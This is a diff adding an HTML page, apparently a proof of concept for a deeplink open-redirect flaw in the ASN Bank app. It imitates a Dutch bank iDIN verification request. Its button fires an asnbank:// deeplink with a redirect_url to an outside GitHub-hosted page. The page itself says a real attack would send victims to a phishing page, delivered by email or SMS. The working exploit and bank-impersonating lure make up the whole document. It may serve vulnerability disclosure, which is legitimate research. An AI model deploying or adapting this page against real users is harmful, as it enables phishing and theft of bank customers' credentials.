@@ -1,0 +1,95 @@
+<!DOCTYPE html>
+<html lang="nl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ASN Bank - iDIN Verificatie</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            max-width: 600px;
+            margin: 50px auto;
+            padding: 20px;
+            background: #f5f5f5;
+        }
+        .container {
+            background: white;
+            padding: 30px;
+            border-radius: 10px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+        }
+        .logo {
+            text-align: center;
+            color: #00A3E0;
+            font-size: 24px;
+            font-weight: bold;
+            margin-bottom: 20px;
+        }
+        .message {
+            margin: 20px 0;
+            line-height: 1.6;
+        }
+        .button {
+            display: inline-block;
+            background: #00A3E0;
+            color: white;
+            padding: 15px 30px;
+            text-decoration: none;
+            border-radius: 5px;
+            margin: 20px 0;
+            font-weight: bold;
+        }
+        .info {
+            background: #e7f3ff;
+            padding: 15px;
+            border-radius: 5px;
+            margin: 20px 0;
+            font-size: 14px;
+        }
+        .warning {
+            background: #fff3cd;
+            padding: 15px;
+            border-radius: 5px;
+            margin: 20px 0;
+            border-left: 4px solid #ffc107;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">🏦 ASN Bank</div>
+        
+        <div class="message">
+            <h2>iDIN Verificatie Vereist</h2>
+            <p>Beste klant,</p>
+            <p>Voor uw veiligheid vragen wij u om uw identiteit te verifiëren via iDIN.</p>
+            <p>Klik op onderstaande knop om het verificatieproces te starten in de ASN Bank app.</p>
+        </div>
+
+        <a href="asnbank://diensten.asnbank.nl/online/idin/?redirect_url=https://raw.githubusercontent.com/Leviiis020/test/main/test.html" 
+           class="button">
+           ✓ Verifieer via iDIN
+        </a>
+
+        <div class="info">
+            <strong>📱 Wat gebeurt er?</strong><br>
+            1. De ASN Bank app wordt geopend<br>
+            2. U wordt doorgestuurd naar het verificatieproces<br>
+            3. Volg de instructies in de app
+        </div>
+
+        <div class="warning">
+            <strong>⚠️ POC DEMONSTRATION</strong><br>
+            This page demonstrates the deeplink vulnerability WITHOUT requiring ADB access.
+            In a real attack, this would redirect to a phishing page that mimics ASN Bank's interface.
+        </div>
+    </div>
+
+    <script>
+        // Log for demonstration purposes
+        console.log('Deeplink POC loaded');
+        console.log('No ADB required - user simply clicks the link');
+        console.log('Attack vector: Phishing email/SMS with deeplink');
+    </script>
+</body>
+</html>
